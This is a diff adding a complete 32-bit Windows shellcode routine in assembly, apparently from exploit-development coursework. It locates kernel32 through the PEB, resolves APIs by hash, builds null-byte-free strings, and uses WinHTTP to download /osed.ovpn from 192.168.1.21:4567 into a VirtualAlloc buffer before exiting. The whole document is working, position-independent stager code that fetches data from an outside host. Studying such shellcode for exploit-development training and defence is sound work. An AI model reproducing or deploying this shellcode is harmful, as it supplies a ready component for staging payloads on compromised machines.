@@ -1,0 +1,314 @@
+start:
+  mov ebp, esp                  ; Prepare new stack frame
+  add esp, 0xfffffdf0           ; instead of "sub esp, 0x210" we use add with negative offset to avoid nullbytes, 0xfffff9f0 
+  
+find_kernel32:
+  xor ecx, ecx
+  mov esi, fs:[ecx + 0x30]      ; ESI = PEB
+  mov esi, [esi + 0xc]          ; ESI = PEB->Ldr
+  mov esi, [esi + 0x1c]         ; ESI = PEB->Ldr.InInitOrder
+
+next_module:
+  mov ebx, [esi + 0x8]          ; EBX = InInitOrder[X].base_address
+  mov edi, [esi + 0x20]         ; EDI = InInitOrder[X].module_name
+  mov esi, [esi]                ; ESI = InInitOrder.Flink (next)
+  cmp [edi + 12*2], cx          ; (Unicode) Check if module_name[12] equals zero, this means that the module name is 11 chars long (kernel32.dll)
+  jne next_module               ; If not move to the next entry
+
+find_sc_func:
+  jmp find_sc_func_bnc          ; Short jump
+
+find_sc_func_ret:
+  pop esi                       ; POP the return address (find_func) from the stack
+  mov [ebp + 0x04], esi         ; Save find_func address for later usage
+  jmp resolve_symbols_kernel32  ;
+
+find_sc_func_bnc:
+  call find_sc_func_ret         ; Relative call with negative offset, this will push find_func address to the stack
+
+
+find_func:
+  pushad                        ; Save all registers, kernel32.dll will be at EBX 
+  mov eax, [ebx + 0x3c]         ; Offset to the PE signature
+  mov edi, [ebx + eax + 0x78]   ; RVA of export table, PE->OptionalHeader->DataDirectory
+  add edi, ebx                  ; Address of export table 
+  mov ecx, [edi + 0x18]         ; Number of Names
+  mov eax, [edi + 0x20]         ; RVA of AddressOfNames
+  add eax, ebx                  ; Address of AddressOfNames array
+  mov [ebp - 4], eax            ; Save the above address for later
+
+find_func_loop:
+  jecxz find_func_end           ; Jump to end if ECX == 0
+  dec ecx                       ; Decrement the names counter
+  mov eax, [ebp - 4]            ; Restore the VMA of AddressOfNames
+  mov esi, [eax + ecx * 4]      ; Get the RVA of the symbol name
+  add esi, ebx                  ; Get the VMA of the symbol name
+
+compute_hash:
+  xor eax, eax                  ; Clear EAX
+  cdq                           ; Clear EDX (cdq = sign-extend the value in the EAX register into the EDX:EAX pair, in this case effectively zeoring EDX)
+  cld                           ; Clear direction register
+
+compute_hash_again:
+  lodsb                         ; Load the next byte of ESI into al
+  test al, al                   ; Check for null terminator
+  jz compute_hash_end           ; Jump to the end
+  ror edx, 0x0e                 ; Rotate EDX 13 bites to the right
+  add edx, eax                  ; Add the new byte to the accumolator
+  jmp compute_hash_again        ; Next iteration 
+
+compute_hash_end:
+
+find_func_compare:
+  cmp edx, [esp + 0x24]         ; Compare the hashed API with the one we supplied
+  jnz find_func_loop            ; If there is no match move to the next API
+  mov edx, [edi + 0x24]         ; RVA of AddressOfNameOrdinals
+  add edx, ebx                  ; VMA of AddressOfNameOrdinals
+  mov cx, [edx + 2*ecx]         ; Get the function ordinal
+  mov edx, [edi + 0x1c]         ; RVA of AddressOfFunctions
+  add edx, ebx                  ; VMA of AddressOfFunctions
+  mov eax, [edx + 4*ecx]        ; Get the function RVA
+  add eax, ebx                  ; Get the function VMA
+  mov [esp + 0x1c], eax         ; Save the address to stack version of EAX (from pushad)
+
+
+find_func_end:
+  popad
+  ret
+
+
+resolve_symbols_kernel32:
+  push 0xe74a77c1               ; Push "ExitProcess" hash to the stack
+  call dword ptr [ebp + 0x04]   ; Call find_func
+  mov [ebp + 0x10], eax         ; Save the address 
+  push 0xa97f1df9               ; Push "LoadLibraryA" hash to the stack
+  call dword ptr [ebp + 0x04]   ; Call find_func
+  mov [ebp + 0x14], eax         ; Save the address
+  push 0x13c66f8a               ; Push "VirtualAlloc" hash to the stack
+  call dword ptr [ebp + 0x04]   ; Call find_func
+  mov [ebp + 0x30], eax         ; Save the address
+
+
+load_winhttp:
+  push 0x616c6c64
+  sub dword ptr [esp + 3], 0x61 ; Remove trailing a
+  push 0x2e707474
+  push 0x686e6977
+  mov eax, esp                  ; Pointer to the string
+  push eax
+  call dword ptr [ebp + 0x14]   ; LoadLibraryA('winhttp.dll') 
+
+resolve_symbols_winhttp:
+  add esp, 0xc                  ; Clean the stack
+  mov ebx, eax                  ; Set the loaded dll's address as base
+  push 0xeb39b925               ; Push "WinHttpOpen" hash to the stack
+  call dword ptr [ebp + 0x04]   ; Call find_func
+  mov [ebp + 0x18], eax         ; Save the address
+  push 0x47061e32               ; Push "WinHttpConnect" hash to the stack
+  call dword ptr [ebp + 0x04]   ; Call find_func
+  mov [ebp + 0x1c], eax         ; Save the address
+  push 0x2de0060f               ; Push "WinHttpOpenRequest" hash to the stack
+  call dword ptr [ebp + 0x04]   ; Call find_func
+  mov [ebp + 0x20], eax         ; Save the address
+  push 0xae2905e0               ; Push "WinHttpSendRequest" hash to the stack
+  call dword ptr [ebp + 0x04]   ; Call find_func
+  mov [ebp + 0x24], eax         ; Save the address
+  push 0x6cf5e46e               ; Push "WinHttpReceiveResponse" hash to the stack
+  call dword ptr [ebp + 0x04]   ; Call find_func
+  mov [ebp + 0x28], eax         ; Save the address
+  push 0xfc88725c               ; Push "WinHttpReadData" hash to the stack
+  call dword ptr [ebp + 0x04]   ; Call find_func
+  mov [ebp + 0x2c], eax         ; Save the address
+
+; Ref: https://gitlab.winehq.org/orudge/wine/-/blob/master/include/winhttp.h
+; WinHttpOpen(
+;   pszAgentW - pointer to UserAgent string
+;   dwAccessType - WINHTTP_ACCESS_TYPE_AUTOMATIC_PROXY  - 4
+;   pszProxyW - WINHTTP_NO_PROXY_NAME - NULL
+;   pszProxyBypassW - WINHTTP_NO_PROXY_BYPASS - NULL
+;   dwFlags - 0
+;) -> Session handle or NULL (fail)
+call_winhttpopen:
+  add esp, 0x18                  ; Clean the stack
+  ; Prepare UserAgent as wide string, avoiding null bytes
+  xor ecx, ecx
+  push ecx
+  mov ecx, 0x41554154
+  sub ecx, 0x41014101
+  push ecx
+  mov ecx, 0x41464155
+  sub ecx, 0x41014101
+  push ecx                      ; TEST as wide string
+  mov eax, esp                  ; Save a pointer to the string
+  xor ecx, ecx                  ; ECX = 0
+  push ecx                      ; dwFlags
+  push ecx                      ; pszProxyBypassW
+  push ecx                      ; pszProxyW
+  mov cl, 4                     ; ECX = 4
+  push ecx                      ; dwAccessType
+  push eax                      ; pszAgentW
+  call dword ptr [ebp + 0x18]   ; call WinHttpOpen
+
+; WinHttpConnect(
+;   hSession - session handle from the above call
+;   pswzServerName - pointer to server address
+;   nServerPort - integer for server port
+;   dwReserved - NULL
+;)
+call_winhttpconnect:
+  add esp, 0x0c                 ; Clean the stack
+  xor ecx, ecx                  ; ECX = 0
+  push ecx                      ; null terminator
+  ; Prepare the server name as a wide string, avoiding null bytes
+  mov ecx, 0x41324133
+  sub ecx, 0x41014101
+  push ecx
+  mov ecx, 0x412f4132
+  sub ecx, 0x41014101
+  push ecx
+  mov ecx, 0x412f4139
+  sub ecx, 0x41014101
+  push ecx
+  mov ecx, 0x41374132
+  sub ecx, 0x41014101
+  push ecx
+  mov ecx, 0x412f4133
+  sub ecx, 0x41014101
+  push ecx
+  mov ecx, 0x413a4132
+  sub ecx, 0x41014101
+  push ecx                      ; 192.168.1.21 as wide string
+  mov ebx, esp                  ; Save pointer
+  xor ecx, ecx                  ; ECX = 0
+  push ecx                      ; dwReserved
+  mov cx, 0x11d7                ; port 4567
+  push ecx                      ; nServerPort
+  push ebx                      ; pswzServerName
+  push eax                      ; hSession
+  call dword ptr [ebp + 0x1c]   ; call WinHttpConnect
+
+; WinHttpOpenRequest(
+;    hConnect - connect handle from the above call
+;    pwszVerb - pointer to HTTP Verb (wide)
+;    pwszObjectName - pointer to URI (wide)
+;    pwszVersion  - pointer to string for http version (wide), if NULL - HTTP/1.1
+;    pwszReferrer - pointer to string for referer - WINHTTP_NO_REFERER - NULL
+;    ppwszAcceptTypes - pointer to strings for accept types - WINHTTP_DEFAULT_ACCEPT_TYPES - NULL
+;    dwFlags - NULL
+;)
+call_winhttpopenrequest:
+  add esp, 0x1c                 ; clean the stack
+  ;; Prepare pointer to wide string 'GET' - pwszVerb
+  xor ecx, ecx                  ; ECX = 0
+  mov cl, 0x54                  ; T\x00\x00\x00
+  push ecx
+  mov ecx, 0x41464148           ; 
+  sub ecx, 0x41014101           ; ECX = G\x00E\x00
+  push ecx
+  mov ebx, esp                  ; pointer to wide string GET
+  ;; Prepare pointer to wide string for requested URI - pwszObjectName
+  xor ecx, ecx
+  push ecx
+  mov ecx, 0x416f4171
+  sub ecx, 0x41014101
+  push ecx
+  mov ecx, 0x41774170
+  sub ecx, 0x41014101
+  push ecx
+  mov ecx, 0x412f4165
+  sub ecx, 0x41014101
+  push ecx
+  mov ecx, 0x41664174
+  sub ecx, 0x41014101
+  push ecx
+  mov ecx, 0x41704130
+  sub ecx, 0x41014101
+  push ecx                      ; /osed.ovpn
+  mov edx, esp                  ; pointer to wide string /osed.ovpn
+  xor ecx, ecx                  ; ECX = 0
+  push ecx                      ; dwFlags
+  push ecx                      ; ppwszAcceptTypes
+  push ecx                      ; pwszReferrer
+  push ecx                      ; pwszVersion
+  push edx                      ; pwszObjectName - /osed.ovpn
+  push ebx                      ; pwszVerb - GET
+  push eax                      ; hConnect
+  call dword ptr [ebp + 0x20]   ; call WinHttpOpenRequest
+  mov [ebp + 0x34], eax         ; Save the request handle
+
+; WinHttpSendRequest(
+;   hRequest  -  handle from the above call
+;   lpszHeaders - WINHTTP_NO_ADDITIONAL_HEADERS - NULL
+;   dwHeadersLength - header len in chars - NULL
+;   lpOptional - pointer to POST data, WINHTTP_NO_REQUEST_DATA - NULL
+;   dwOptionalLength - size of lpOptional - NULL
+;   dwTotalLength - content-length - NULL as there is no body
+;   dwContext - NULL 
+;)
+call_winhttpsendrequest:
+  add esp, 0x20                 ; Clean the stack
+  xor ecx, ecx                  ; ECX = 0
+  push ecx                      ; dwContext
+  push ecx                      ; dwTotalLength
+  push ecx                      ; dwOptionalLength
+  push ecx                      ; lpOptional
+  push ecx                      ; dwHeadersLength
+  push ecx                      ; lpszHeaders
+  push eax                      ; hRequest
+  call dword ptr [ebp + 0x24]   ; call WinHttpSendRequest
+
+; WinHttpReceiveResponse(
+;   hRequest - request handle from WinHttpOpenRequest
+;   lpReserved - NULL
+;)
+call_winhttpreceiveresponse:
+  xor ecx, ecx                  ; ECX = 0
+  push ecx                      ; lpReserved
+  push [ebp + 0x34]             ; hRequest
+  call dword ptr [ebp + 0x28]   ; call WinHttpReceiveResponse
+
+; Allocate a temp buffer to read the http response
+call_virtualalloc:
+  xor ecx, ecx                  ; ECX = 0
+  mov cl, 0x04                  ; ECX = 4
+  push ecx                      ; flProtect
+  mov cx, 0x2fff                ;
+  inc ecx                       ; ECX = 3000
+  push ecx                      ; flAllocationType
+  xor ecx, ecx                  ; ECX = 0
+  inc ecx                       ; ECX = 1
+  push ecx                      ; dwSize  - it will be rounded up to the next page boundary (4KB)
+  dec ecx                       ; ECX = 0
+  push ecx                      ; lpAddress
+  call dword ptr [ebp + 0x30]   ; call VirtualAlloc
+  mov [ebp + 0x38], eax         ; Save the returned address
+  mov ebx, [ebp + 0x38]         ; VirtualAlloc allocation
+
+; WinHttpReadData(
+;   hRequest - request handle from WinHttpOpenRequest
+;   lpBuffer - buffer to store the read data
+;   dwNumberOfBytesToRead - how many bytes to read
+;   lpdwNumberOfBytesRead - how many bytes the api was able to read
+;)
+call_winhttpreaddata:
+  lea eax, [esp - 0x100]        ; writable dword
+  push eax                      ; lpdwNumberOfBytesRead
+  xor ecx, ecx                  ; ECX = 0
+  inc ecx                       ; ECX = 1
+  shl ecx, 0xc                  ; ECX 0x00001000 - 4096 bytes
+  push ecx                      ; dwNumberOfBytesToRead
+  push ebx                      ; lpBuffer
+  push [ebp + 0x34]             ; hRequest
+  call dword ptr [ebp + 0x2c]   ; call WinHttpReadData
+
+  xor ecx, ecx                  ; ECX = 0
+  mov eax, [esp - 0x100]        ; check how many bytes were read
+  add ebx, eax                  ; Increment the buffer for the new data
+  cmp eax, ecx                  ; if bytes read is 0 then this is the whole data
+  jnz call_winhttpreaddata
+
+exit_process:
+  xor ecx, ecx                  ; Zero out ecx
+  push ecx                      ; exit code
+  push 0xffffffff               ; process handle
+  call dword ptr [ebp + 0x10]   ; Call ExitProcess
